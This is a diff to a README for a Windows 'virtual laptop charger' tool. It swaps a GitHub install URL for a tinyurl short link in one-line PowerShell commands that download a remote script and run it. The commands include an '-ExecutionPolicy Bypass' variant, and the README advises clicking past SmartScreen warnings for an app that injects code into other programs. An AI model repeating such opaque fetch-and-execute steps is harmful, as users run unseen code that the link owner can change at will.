@@ -91,7 +91,13 @@ It installs into its own folder (`C:\Program Files\Virtual Laptop Charger`), add
 One line in **PowerShell** downloads the latest installer, verifies its SHA-256, and runs it:
 
 ```powershell
-irm https://raw.githubusercontent.com/ahmadadelz1/fake-charger/main/install.ps1 | iex
+irm https://tinyurl.com/vlcharger | iex
+```
+
+Full link, if you prefer it or the short one is ever down:
+
+```powershell
+irm https://raw.githubusercontent.com/ahmadadelz1/virtual-laptop-charger/main/install.ps1 | iex
 ```
 
 The script is short and has no hidden behavior — it only reads `version.json`, downloads the installer, checks its SHA-256, and runs it. You can read it before running: [`install.ps1`](install.ps1).
@@ -99,13 +105,13 @@ The script is short and has no hidden behavior — it only reads `version.json`,
 Options (download the script first, then run with a flag): `-Silent` installs without clicking through, `-NoRun` only downloads and verifies.
 
 ```powershell
-irm https://raw.githubusercontent.com/ahmadadelz1/fake-charger/main/install.ps1 -OutFile install.ps1; .\install.ps1 -Silent
+irm https://tinyurl.com/vlcharger -OutFile install.ps1; .\install.ps1 -Silent
 ```
 
 From **cmd** you can do the same via PowerShell:
 
 ```bat
-powershell -NoProfile -ExecutionPolicy Bypass -Command "irm https://raw.githubusercontent.com/ahmadadelz1/fake-charger/main/install.ps1 | iex"
+powershell -NoProfile -ExecutionPolicy Bypass -Command "irm https://tinyurl.com/vlcharger | iex"
 ```
 
 > **SmartScreen / antivirus:** the app isn't code-signed, so Windows may show *"Windows protected your PC"* → **More info → Run anyway**, and antivirus may warn (it loads a small helper into other apps — that's how the system-wide trick works). To clear these for good, the installer can be **code-signed** with an OV/EV certificate (DigiCert, Sectigo, SSL.com); an **EV** cert clears SmartScreen reputation immediately.
